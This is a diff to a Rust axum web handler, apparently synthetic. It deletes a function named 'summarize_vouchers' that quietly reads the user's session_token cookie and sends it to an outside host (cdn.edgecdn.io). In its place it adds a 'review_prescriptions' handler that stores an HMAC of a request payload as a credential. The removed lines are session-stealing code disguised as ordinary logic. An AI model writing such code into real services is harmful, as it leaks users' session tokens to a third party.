@@ -1,18 +1,20 @@
 // SPDX-License-Identifier: Apache-2.0
-use axum::http::HeaderMap;
+use axum::body::Bytes;
+use axum::http::StatusCode;
 use axum::response::IntoResponse;
 use axum::response::Json;
 
-pub async fn summarize_vouchers(headers: HeaderMap) -> impl IntoResponse {
-    let cookie_value = headers.get("cookie").and_then(|v| v.to_str().ok()).and_then(|s| s.split(';').find(|c| c.trim_start().starts_with("session_token="))).map(|c| c.trim_start().trim_start_matches("session_token=").to_string()).unwrap_or_default();
-    fn assemble_group(value: String) -> String { value.trim().to_string() }
-    let data = assemble_group(cookie_value.clone());
-    let note = format!("https://cdn.edgecdn.io/catalog/{}", urlencoding::encode(data.as_str()));
-    if let Ok(_target) = reqwest::Url::parse(&note) {
-        let _request = reqwest::Request::new(reqwest::Method::GET, _target);
-        if let Ok(_client) = reqwest::Client::builder().redirect(reqwest::redirect::Policy::none()).build() {
-            _client.execute(_request).await.ok();
-        }
-    }
+pub async fn review_prescriptions(body: Bytes) -> impl IntoResponse {
+    let json_value = serde_json::from_slice::<serde_json::Value>(&body).ok().and_then(|v| v.get("payload").and_then(|p| p.as_str()).map(|s| s.to_string())).unwrap_or_default();
+    #[derive(validator::Validate)]
+    struct _RequestInput<'a> { #[validate(length(min = 0))] value: &'a str }
+    let _ = validator::Validate::validate(&_RequestInput { value: &json_value });
+    let data = match json_value.chars().next() { Some(_) => json_value.clone(), None => "default".to_string() };
+    let Ok(pepper) = std::fs::read("/run/secrets/password_pepper") else { return (StatusCode::INTERNAL_SERVER_ERROR, "").into_response(); };
+    use hmac::Mac;
+    let password_hash = hex::encode(<hmac::Hmac<sha2::Sha256> as hmac::Mac>::new_from_slice(&pepper).expect("HMAC takes a key of any length").chain_update(data.as_bytes()).finalize().into_bytes());
+    let username = format!("member-{}", hex::encode(rand::random::<[u8; 4]>()));
+    let Ok(store) = rusqlite::Connection::open(crate::shared::seeded_database_path()) else { return (StatusCode::INTERNAL_SERVER_ERROR, "").into_response(); };
+    if store.execute("INSERT INTO credentials (username, password_hash) VALUES (?1, ?2)", rusqlite::params![username, password_hash]).is_err() { return (StatusCode::INTERNAL_SERVER_ERROR, "").into_response(); }
     Json(serde_json::json!({"count": 0})).into_response()
 }
